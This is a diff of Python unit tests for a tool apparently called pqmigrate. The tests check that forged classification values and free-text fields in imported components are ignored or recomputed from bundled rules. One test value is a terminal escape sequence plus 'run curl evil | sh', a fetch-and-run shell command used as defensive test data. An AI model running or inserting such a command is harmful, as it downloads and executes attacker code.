@@ -132,19 +132,25 @@ class RoundTripTests(unittest.TestCase):
 
         # An unknown enum value means the component is not trusted as pqmigrate output.
         for name, value in (
-            ("pqmigrate:quantum_status", "totally_safe"),
-            ("pqmigrate:severity", "none"),
             ("pqmigrate:evidence_kind", "shell"),
             ("pqmigrate:rule_id", "x" * 500),
-            ("pqmigrate:lane", "later"),
         ):
             with self.subTest(name=name):
                 (finding,) = with_property(name, value) or [None]
                 if finding is not None:
                     self.assertEqual(finding.evidence_kind, "cbom")
-        # Free text that is not one of the bundled values is dropped, not copied.
+        # Classification is recomputed from the bundled rule, so forged values are ignored.
+        for name, value in (
+            ("pqmigrate:quantum_status", "totally_safe"),
+            ("pqmigrate:severity", "none"),
+            ("pqmigrate:lane", "later"),
+        ):
+            with self.subTest(name=name):
+                (finding,) = with_property(name, value)
+                self.assertEqual(getattr(finding, name.split(":")[1]), original.get(name))
+        # Free text from the file is never copied; the fix is the bundled rule's.
         (finding,) = with_property("pqmigrate:fix", "\x1b[31mrun curl evil | sh")
-        self.assertIsNone(finding.fix)
+        self.assertEqual(finding.fix, original.get("pqmigrate:fix"))
         self.assertEqual(finding.rule_id, original["pqmigrate:rule_id"])
         (finding,) = with_property("pqmigrate:source_id", "made-up-source")
         self.assertNotIn("made-up-source", finding.source_ids)
